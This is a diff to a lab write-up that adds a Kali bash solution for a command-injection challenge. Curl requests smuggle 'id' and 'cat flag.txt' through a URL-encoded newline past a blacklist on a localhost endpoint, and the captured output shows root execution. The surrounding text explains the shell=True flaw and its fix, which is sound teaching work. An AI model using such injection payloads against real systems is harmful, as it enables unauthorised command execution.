@@ -141,6 +141,40 @@ $ python3 solves/s20_cmdi.py
 
 **Why it works:** `shell=True` hands the whole string to `/bin/sh`, whose grammar has more separators than any short blacklist covers. The fix is `subprocess.run(["getent", "hosts", host])` (no shell, input as a single argument) plus validation of the hostname format.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s20 -->
+_File: `challenges/web/scripts/lab/solves/s20_cmdi.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 20 Command injection from a Kali terminal: ; & | ` $ are blocked; a URL-encoded newline (%0a) separates commands.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+U=http://localhost:5000/tools/lookup
+curl -s "$U?host=x;id" | head -c 150; echo
+curl -s "$U?host=x%0aid" | head -c 200; echo
+curl -s "$U?host=x%0acat%20flag.txt" | tee /tmp/wk/w20; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w20 | head -1)"
+```
+<!-- END demo-kali s20 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s20 -->
+```text
+$ bash solves/s20_cmdi.sh
+{"error":"character ';' not allowed"}
+
+{"output":"uid=0(root) gid=0(root) groups=0(root)\n"}
+
+{"output":"FLAG{newline_is_a_command_separator}\n"}
+
+[+] FLAG: FLAG{newline_is_a_command_separator}
+```
+<!-- END demo-kali-output s20 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
